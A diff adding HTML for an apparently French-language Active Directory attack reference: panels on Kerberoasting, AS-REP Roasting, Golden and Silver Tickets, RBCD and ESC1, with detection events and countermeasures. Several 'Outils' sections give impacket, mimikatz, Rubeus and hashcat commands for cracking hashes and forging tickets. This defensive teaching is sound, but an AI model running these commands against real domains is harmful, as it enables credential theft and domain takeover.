+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-trust-ticket" aria-controls="ad-p-trust-ticket" aria-selected="false" tabindex="-1" data-chemin="confiances/trust-ticket" data-panneau="trust-ticket">Trust Ticket</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Exchange" data-parent="exchange">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-proxylogon" aria-controls="ad-p-proxylogon" aria-selected="false" tabindex="-1" data-chemin="exchange/proxylogon" data-panneau="proxylogon">ProxyLogon</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-proxyshell" aria-controls="ad-p-proxyshell" aria-selected="false" tabindex="-1" data-chemin="exchange/proxyshell" data-panneau="proxyshell">ProxyShell</button>
+  </div>
+  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Écosystème" data-parent="ecosysteme">
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm">SCCM / MECM</button>
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sauvegardes">Sauvegardes</button>
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd">Bases de données</button>
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj">Mises à jour</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : SCCM / MECM" data-parent="ecosysteme/sccm">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-pxe" aria-controls="ad-p-sccm-pxe" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-pxe" data-panneau="sccm-pxe">PXE — secrets dans les images</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-client-push" aria-controls="ad-p-sccm-client-push" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-client-push" data-panneau="sccm-client-push">Client push install</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-naa" aria-controls="ad-p-sccm-naa" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-naa" data-panneau="sccm-naa">NAA et secrets de stratégie</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Sauvegardes" data-parent="ecosysteme/sauvegardes">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sauvegardes-ntds" aria-controls="ad-p-sauvegardes-ntds" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sauvegardes/sauvegardes-ntds" data-panneau="sauvegardes-ntds">Restaurer la base AD</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Bases de données" data-parent="ecosysteme/bdd">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-mssql-liens" aria-controls="ad-p-mssql-liens" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd/mssql-liens" data-panneau="mssql-liens">MSSQL — liens de confiance</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Mises à jour" data-parent="ecosysteme/maj">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-wsus" aria-controls="ad-p-wsus" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj/wsus" data-panneau="wsus">WSUS</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Mouvement latéral" data-parent="lateral">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-hash" aria-controls="ad-p-pass-the-hash" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-hash" data-panneau="pass-the-hash">Pass-the-Hash</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-ticket" aria-controls="ad-p-pass-the-ticket" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-ticket" data-panneau="pass-the-ticket">Pass-the-Ticket</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-certificate" aria-controls="ad-p-pass-the-certificate" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-certificate" data-panneau="pass-the-certificate">Pass-the-Certificate</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-execution-distante" aria-controls="ad-p-execution-distante" aria-selected="false" tabindex="-1" data-chemin="lateral/execution-distante" data-panneau="execution-distante">Exécution distante</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Escalade locale Windows" data-parent="local">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-potato" aria-controls="ad-p-potato" aria-selected="false" tabindex="-1" data-chemin="local/potato" data-panneau="potato">Potato</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-privileges" aria-controls="ad-p-privileges" aria-selected="false" tabindex="-1" data-chemin="local/privileges" data-panneau="privileges">Privilèges abusables</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-groupes-integres" aria-controls="ad-p-groupes-integres" aria-selected="false" tabindex="-1" data-chemin="local/groupes-integres" data-panneau="groupes-integres">Groupes intégrés</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-printnightmare" aria-controls="ad-p-printnightmare" aria-selected="false" tabindex="-1" data-chemin="local/printnightmare" data-panneau="printnightmare">PrintNightmare</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-uac-bypass" aria-controls="ad-p-uac-bypass" aria-selected="false" tabindex="-1" data-chemin="local/uac-bypass" data-panneau="uac-bypass">Contournement d&#39;UAC</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Persistance domaine" data-parent="persistence">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-skeleton-key" aria-controls="ad-p-skeleton-key" aria-selected="false" tabindex="-1" data-chemin="persistence/skeleton-key" data-panneau="skeleton-key">Skeleton Key</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-dcshadow" aria-controls="ad-p-dcshadow" aria-selected="false" tabindex="-1" data-chemin="persistence/dcshadow" data-panneau="dcshadow">DCShadow</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adminsdholder" aria-controls="ad-p-adminsdholder" aria-selected="false" tabindex="-1" data-chemin="persistence/adminsdholder" data-panneau="adminsdholder">AdminSDHolder</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sid-history" aria-controls="ad-p-sid-history" aria-selected="false" tabindex="-1" data-chemin="persistence/sid-history" data-panneau="sid-history">SID History</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-krbtgt-double-reset" aria-controls="ad-p-krbtgt-double-reset" aria-selected="false" tabindex="-1" data-chemin="persistence/krbtgt-double-reset" data-panneau="krbtgt-double-reset">krbtgt : réinitialiser deux fois</button>
+  </div>
+  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Hybride Entra ID &amp; ADFS" data-parent="hybride">
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/connect">Entra Connect</button>
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud">AD vers le cloud</button>
+    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/adfs">ADFS</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Entra Connect" data-parent="hybride/connect">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adsync" aria-controls="ad-p-adsync" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/adsync" data-panneau="adsync">Compte de synchronisation</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-syncvalence" aria-controls="ad-p-syncvalence" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/syncvalence" data-panneau="syncvalence">Syncvalence</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-seamless-sso" aria-controls="ad-p-seamless-sso" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/seamless-sso" data-panneau="seamless-sso">Seamless SSO</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : AD vers le cloud" data-parent="hybride/cloud">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-cloud-kerberos-trust" aria-controls="ad-p-cloud-kerberos-trust" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud/cloud-kerberos-trust" data-panneau="cloud-kerberos-trust">Cloud Kerberos trust</button>
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-prt-theft" aria-controls="ad-p-prt-theft" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud/prt-theft" data-panneau="prt-theft">Vol de PRT</button>
+  </div>
+  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : ADFS" data-parent="hybride/adfs">
+    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adfs-golden" aria-controls="ad-p-adfs-golden" aria-selected="false" tabindex="-1" data-chemin="hybride/adfs/adfs-golden" data-panneau="adfs-golden">Golden Federation</button>
+  </div>
+
+  <div class="ad-panneaux">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberos-cles" aria-labelledby="ad-t-kerberos-cles" data-panneau="kerberos-cles">
+      <h2>Kerberos : qui chiffre quoi</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Trois clés, trois tickets. Avant de lire les attaques, il faut voir qui chiffre quoi : le client scelle sa demande avec la clé de son compte, le KDC scelle le TGT avec la clé <code>krbtgt</code>, et le ticket de service avec la clé du service. Chaque clé volée ouvre une attaque différente.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/kerberos-cles.html" title="Kerberos — trois clés, trois tickets" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/kerberos-cles.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Les trois clés</h3>
+      <div class="ad-texte">Une clé Kerberos, c&rsquo;est le hash d&rsquo;un mot de passe (ou sa version AES) utilisé comme clé de chiffrement. Le KDC possède toutes les clés du domaine ; personne d&rsquo;autre ne possède la sienne.</div>
+      <div class="ad-point"><strong>Clé du compte</strong> = hash du mot de passe de l&rsquo;utilisateur. Elle sert à la pré-authentification. La voler sans pré-auth, c&rsquo;est <strong>AS-REP Roasting</strong>.</div>
+      <div class="ad-point"><strong>Clé krbtgt</strong> = hash du compte <code>krbtgt</code>, deux fois par domaine (deux mots de passe historiques). La posséder permet de forger n&rsquo;importe quel TGT : <strong>Golden Ticket</strong>.</div>
+      <div class="ad-point"><strong>Clé du service</strong> = hash du compte qui porte un SPN. Un ticket de service scellé avec elle se craque hors ligne : <strong>Kerberoasting</strong>. La posséder permet de forger ce ticket soi-même : <strong>Silver Ticket</strong>.</div>
+      <h3>Ce qu&#39;il faut retenir</h3>
+      <div class="ad-point">Le TGT circule toujours <strong>scellé</strong> : le client le transporte sans jamais pouvoir le lire.</div>
+      <div class="ad-point">Le <strong>PAC</strong> (liste de groupes, SID, droits) voyage à l&rsquo;intérieur du TGT et du ticket de service — c&rsquo;est lui que les forges de tickets falsifient.</div>
+      <div class="ad-point">Un ticket n&rsquo;appelle pas le KDC à chaque usage : présenter un ticket de service forgé ne laisse <strong>aucune trace</strong> sur le contrôleur de domaine.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberoasting" aria-labelledby="ad-t-kerberoasting" data-panneau="kerberoasting">
+      <h2>Kerberoasting</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un compte du domaine, sans privilège particulier, suffit pour demander un ticket de service (TGS). Le contrôleur de domaine le chiffre avec la clé du compte de service : l&rsquo;attaquant n&rsquo;a plus qu&rsquo;à le craquer hors ligne — vite si RC4, lentement si AES-256.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/kerberoasting.html" title="Kerberoasting — le TGS comme butin" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/kerberoasting.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Dans un TGS, la partie chiffrée l&rsquo;est avec la clé du <strong>service</strong> (le hash NTLM ou la clé AES du compte qui porte le SPN). Le KDC ne garde rien pour lui : il fabrique ce bloc et le renvoie à quiconque le demande, sans exiger le moindre droit sur le compte de service.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : n&rsquo;importe quel compte du domaine capable de faire une requête LDAP (énumération) et une demande Kerberos.</div>
+      <div class="ad-point"><strong>Butin</strong> : un blob chiffré avec une clé dérivée d&rsquo;un mot de passe — donc cassable hors ligne, sans interagir avec le DC.</div>
+      <div class="ad-point"><strong>Cible idéale</strong> : comptes de service avec un mot de passe ancien, notamment ceux dont le <code>msDS-SupportedEncryptionTypes</code> autorise encore RC4.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-texte">Côté contrôleur de domaine, tout se joue sur l&rsquo;événement <strong>4769</strong> (demande de ticket de service) : un même compte demande des TGS pour de nombreux SPN, avec un chiffrement RC4 (etype 0x17) alors que le compte de service supporte AES, et sans ticket 4771 ou 4768 correspondant beforehand.</div>
+      <div class="ad-point"><strong>4769 en rafale</strong> : nombre de SPN distincts demandés par un utilisateur, bien supérieur à son habitude.</div>
+      <div class="ad-point"><strong>RC4 forcé</strong> : <code>Options</code> à 0x40810010 et etype 0x17 pour un service qui a une clé AES — signature typique de Rubeus <code>kerberoast</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : mots de passe de service longs (25+ caractères) et aléatoires, comptes gMSA, désactivation de RC4.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-as-rep-roasting" aria-labelledby="ad-t-as-rep-roasting" data-panneau="as-rep-roasting">
+      <h2>AS-REP Roasting</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le pendant du Kerberoasting, côté TGT. Pour un compte dont la pré-authentification est désactivée, le KDC répond à n&rsquo;importe qui avec un AS-REP scellé par la clé du compte. Pas de mot de passe demandé, pas de vérification : le hash part dans la nature.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/as-rep-roasting.html" title="AS-REP Roasting — la pré-authentification en option" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/as-rep-roasting.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Kerberoasting contre AS-REP Roasting</h3>
+      <div class="ad-point"><strong>Message visé</strong> : TGS-REP (ticket de service) contre AS-REP (réponse du KDC, avant le TGT).</div>
+      <div class="ad-point"><strong>Prérequis côté cible</strong> : un compte avec SPN (souvent un compte de service) contre un compte <strong>sans pré-authentification</strong> (souvent un simple utilisateur).</div>
+      <div class="ad-point"><strong>Prérequis côté attaquant</strong> : un compte du domaine pour l&rsquo;énumération LDAP — ou rien du tout si les noms de comptes sont déjà connus.</div>
+      <div class="ad-point"><strong>Butin</strong> : dans les deux cas le mot de passe <strong>en clair</strong> après crack, directement utilisable.</div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La pré-authentification est là pour empêcher exactement cela : sans elle, le KDC accepte une demande AS-REQ anonyme et renvoie une partie chiffrée avec la clé du compte. Cette partie devient un oracle hors ligne : on essaye des mots de passe, on rechiffre, on compare.</div>
+      <div class="ad-point">Le casse se repère dans l&rsquo;attribut <code>userAccountControl</code> : le drapeau <strong>DONT_REQ_PREAUTH</strong> (<code>0x400000</code>).</div>
+      <div class="ad-point">C&rsquo;est une case « Ne pas exiger d&rsquo;authentification Kerberos préalable » dans la console — souvent cochée pour compatibilité avec de vieux systèmes.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4768</strong> (demande de TGT) sans champ <code>Pre-AuthType</code>, c&rsquo;est-à-dire sans pré-authentification, pour un compte qui n&rsquo;a pas d&rsquo;usage légitime de cette configuration.</div>
+      <div class="ad-point">Un <code>etype</code> <strong>0x17</strong> (RC4) sur ces demandes : la signature d&rsquo;un outil qui demande explicitement du RC4.</div>
+      <div class="ad-point"><strong>Parade</strong> : trouver et corriger les comptes concernés (<code>Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}</code>), ou les doter d&rsquo;un mot de passe long et surveillé.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-GetNPUsers domaine/ -usersfile comptes.txt -format hashcat -outputfile hashes.txt</code></div>
+      <div class="ad-point"><code>hashcat -m 18200 hashes.txt wordlist.txt</code> ; côté Windows, <code>Rubeus asreproast /format:hashcat</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-golden-ticket" aria-labelledby="ad-t-golden-ticket" data-panneau="golden-ticket">
+      <h2>Golden Ticket</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec le hash du compte <code>krbtgt</code>, on ne vole plus de ticket : on les fabrique. Un Golden Ticket est un TGT forgé pour n&rsquo;importe quel utilisateur, avec n&rsquo;importe quels groupes, valable dix ans. Le KDC le déchiffre avec sa propre clé et le reconnaît comme légitime.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/golden-ticket.html" title="Golden Ticket — forger le sésame du domaine" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/golden-ticket.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le KDC ne garde aucune trace des tickets qu&rsquo;il émet. Pour vérifier un TGT, il le déchiffre avec la clé <code>krbtgt</code> et fait confiance à ce qui est écrit dedans. Celui qui possède cette clé peut donc écrire ce qu&rsquo;il veut : nom, RID, groupes, durées.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le hash NTLM ou la clé AES du compte <code>krbtgt</code> (DSSync, dump d&rsquo;un DC, sauvegarde de la base).</div>
+      <div class="ad-point"><strong>Portée</strong> : tout le domaine, tous les services, y compris ceux qui ne sont pas encore installés.</div>
+      <div class="ad-point"><strong>Durée de vie</strong> : le ticket est valable tant que le mot de passe <code>krbtgt</code> avec lequel il a été scellé n&rsquo;a pas changé — resetter le mot de passe de « l&rsquo;utilisateur » forgé ne sert à rien.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769 sans 4768</strong> : demandes de tickets de service sans demande de TGT correspondante pour le même compte.</div>
+      <div class="ad-point"><strong>4769 avec un TGT anormalement ancien</strong> : champ <code>Ticket Start</code> ou âge du ticket très supérieur à la durée de vie par défaut (10 heures).</div>
+      <div class="ad-point">Comptes qui n&rsquo;existent pas, ou appartiennent à des groupes incohérents, vus côté services (4624, 4672).</div>
+      <div class="ad-point"><strong>Parade</strong> : réinitialiser <code>krbtgt</code> <strong>deux fois</strong> à chaque compromission (mot de passe actuel puis historique), et limiter l&rsquo;accès à DCSync (droit <code>Replicating Directory Changes</code>).</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_krbtgt&gt; -domain-sid S-1-5-21-… administrateur</code> puis <code>export KRB5CCNAME=administrateur.ccache</code>.</div>
+      <div class="ad-point">Côté Windows : <code>mimikatz &quot;kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /krbtgt:&lt;hash&gt; /id:500 /ptt&quot;</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-silver-ticket" aria-labelledby="ad-t-silver-ticket" data-panneau="silver-ticket">
+      <h2>Silver Ticket</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Pas besoin du hash <code>krbtgt</code> : avec la clé d&rsquo;un seul compte de service, on forge directement le ticket de service. Le contrôleur de domaine n&rsquo;est jamais sollicité, et le service, lui, déchiffre avec sa propre clé : pour lui, tout est normal.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/silver-ticket.html" title="Silver Ticket — un ticket de service forgé de toutes pièces" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/silver-ticket.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Golden contre Silver</h3>
+      <div class="ad-point"><strong>Clé nécessaire</strong> : <code>krbtgt</code> (tout le domaine) contre la clé d&rsquo;un <strong>seul</strong> compte de service.</div>
+      <div class="ad-point"><strong>Ticket forgé</strong> : le TGT, donc accès à tout contre un ticket de service, limité au service visé (CIFS sur un serveur, HTTP sur un autre).</div>
+      <div class="ad-point"><strong>Passage par le KDC</strong> : oui, il valide le TGT forgé et émet un vrai ticket de service ; non, jamais contacté.</div>
+      <div class="ad-point"><strong>Traces côté DC</strong> : 4769 sans 4768 pour le Golden ; <strong>aucune</strong> pour le Silver — les logs sont seulement sur le serveur du service.</div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le service fait confiance à ce qu&rsquo;il arrive à déchiffrer avec sa propre clé. Il ne demande pas au KDC si le ticket a vraiment été émis. Les droits (le PAC) sont falsifiés en même temps que le ticket : le service voit un administrateur.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la clé du compte de service (hash NTLM ou AES), qui sort d&rsquo;un Kerberoasting réussi ou d&rsquo;un DCSync.</div>
+      <div class="ad-point"><strong>Limite</strong> : un ticket CIFS ne vaut que pour le partage de fichiers ; pour WMI, pour la planification de tâches ou pour LDAP, il faut reforger un ticket pour le SPN correspondant.</div>
+      <div class="ad-point">Groupes restreints dans un PAC forgé : on n&rsquo;obtient pas tout ce qu&rsquo;un Golden Ticket donne, mais on reste invisible du DC.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Sur le serveur du service : <strong>4624</strong> avec un compte Administrateur alors qu&rsquo;il n&rsquo;y a aucune ouverture de session correspondante sur le domaine.</div>
+      <div class="ad-point"><strong>4769 absent</strong> côté DC alors que le service a bien accepté un ticket : l&rsquo;absence de log est elle-même un indice.</div>
+      <div class="ad-point"><strong>Parade</strong> : comptes de service sous gMSA avec mots de passe longs, désactivation de RC4, et validation du PAC par les services qui le permettent.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_service&gt; -spn cifs/srv01.domaine.lab administrateur</code>.</div>
+      <div class="ad-point">Côté Windows : <code>Rubeus silver /user:Administrateur /service:cifs /target:srv01.domaine.lab /rc4:&lt;hash&gt; /ptt</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-diamond-ticket" aria-labelledby="ad-t-diamond-ticket" data-panneau="diamond-ticket">
+      <h2>Diamond Ticket</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-overpass-the-hash" aria-labelledby="ad-t-overpass-the-hash" data-panneau="overpass-the-hash">
+      <h2>Overpass-the-Hash</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-rbcd" aria-labelledby="ad-t-rbcd" data-panneau="rbcd">
+      <h2>RBCD</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Resource-Based Constrained Delegation. Aucun mot de passe en poche, mais un droit d&rsquo;écriture sur un serveur : on y inscrit l&rsquo;autorisation « ce compte peut agir au nom de n&rsquo;importe qui ». Le KDC s&rsquo;exécute et délivre un ticket d&rsquo;administrateur pour cette machine.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/rbcd.html" title="RBCD — la délégation s&#39;écrit sur la cible" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/rbcd.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Dans une délégation contrainte classique, c&rsquo;est l&rsquo;<strong>administrateur du domaine</strong> qui déclare, sur un compte de service, vers quels services il peut déléguer. Le RBCD inverse la logique : c&rsquo;est l&rsquo;objet <strong>cible</strong> qui porte la liste des comptes autorisés à agir en son nom. Et cet attribut se modifie par LDAP, comme n&rsquo;importe quelle propriété.</div>
+      <div class="ad-point"><strong>Prérequis 1</strong> : un droit d&rsquo;écriture sur le compte machine ou serveur visé (<code>GenericWrite</code>, <code>GenericAll</code>, <code>WriteProperty</code>, propriété de l&rsquo;objet, <code>WriteDACL</code>).</div>
+      <div class="ad-point"><strong>Prérequis 2</strong> : un compte dont on possède le mot de passe ou la clé <strong>et qui porte un SPN</strong>. Le plus simple : créer un compte machine, l&rsquo;<code>MachineAccountQuota</code> par défaut en autorise dix.</div>
+      <div class="ad-point"><strong>Butin</strong> : un ticket de service pour n&rsquo;importe quel utilisateur (administrateur du domaine compris) sur la seule machine ciblée.</div>
+      <h3>Pourquoi le SPN est obligatoire</h3>
+      <div class="ad-texte">S4U est un service qui agit au nom d&rsquo;un utilisateur : il faut donc être un service. Le KDC refuse S4U2Self pour un compte sans SPN. Un compte machine en a un par défaut, un utilisateur lambda non.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> : modification de l&rsquo;attribut <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> d&rsquo;un ordinateur — le signal le plus fiable, et rare en usage légitime.</div>
+      <div class="ad-point"><strong>4769</strong> avec l&rsquo;option <code>0x40810000</code> (S4U) pour un ticket vers une machine, alors que le compte demandeur n&rsquo;est pas un service connu.</div>
+      <div class="ad-point"><strong>Parade</strong> : <code>MachineAccountQuota</code> à 0, audits sur les écritures d&rsquo;attributs de délégation, et revue des droits <code>GenericWrite</code> / <code>GenericAll</code> remis aux comptes du service desk.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-rbcd domaine/user -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -action write</code>.</div>
+      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/PC-MALVEILLANT$ -hashes :&lt;hash&gt;</code> — puis <code>export KRB5CCNAME</code> et <code>impacket-psexec -k -no-pass</code>.</div>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-contrainte" aria-labelledby="ad-t-delegation-contrainte" data-panneau="delegation-contrainte">
+      <h2>Délégation contrainte classique</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-s4u2self" aria-labelledby="ad-t-s4u2self" data-panneau="s4u2self">
+      <h2>S4U2Self</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-non-contrainte" aria-labelledby="ad-t-delegation-non-contrainte" data-panneau="delegation-non-contrainte">
+      <h2>Délégation non contrainte</h2>
+      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+    </article>
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc1" aria-labelledby="ad-t-esc1" data-panneau="esc1">
+      <h2>ESC1</h2>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un modèle de certificat mal configuré laisse l&rsquo;inscrit écrire lui-même son identité dans la demande. On demande donc un certificat au nom de l&rsquo;administrateur du domaine, la CA le signe, et ce bout de papier ouvre toutes les portes — y compris Kerberos.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc1.html" title="ESC1 — un certificat au nom de l&#39;admin" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc1.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Le modèle fautif</h3>
+      <div class="ad-texte">ESC1 ne dépend pas d&rsquo;un bug mais de quatre cases cochées dans un même modèle de certificat, et accessibles à un compte ordinaire.</div>
+      <div class="ad-point"><strong>Le nom est fourni par l&rsquo;inscrit</strong> : drapeau <code>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT</code> (<code>msPKI-Certificate-Name-Flag</code>).</div>
+      <div class="ad-point"><strong>L&rsquo;EKU autorise l&rsquo;authentification</strong> : Client Authentication, Any Purpose, ou pas d&rsquo;EKU du tout.</div>
+      <div class="ad-point"><strong>N&rsquo;importe qui peut s&rsquo;inscrire</strong> : <code>Domain Users</code> ou <code>Authenticated Users</code> dans les droits d&rsquo;inscription.</div>
+      <div class="ad-point"><strong>Aucun garde-fou</strong> : ni approbation par un responsable, ni nombre de signatures autorisées requis.</div>
+      <h3>Pourquoi ça marche — et quand ça ne marche plus</h3>
+      <div class="ad-texte">La CA appose sa signature sur l&rsquo;identité inscrite dans la demande. Elle ne compare pas le nom demandé avec l&rsquo;identité de l&rsquo;inscrit : c&rsquo;est le rôle du modèle, et il a été configuré pour laisser faire.</div>
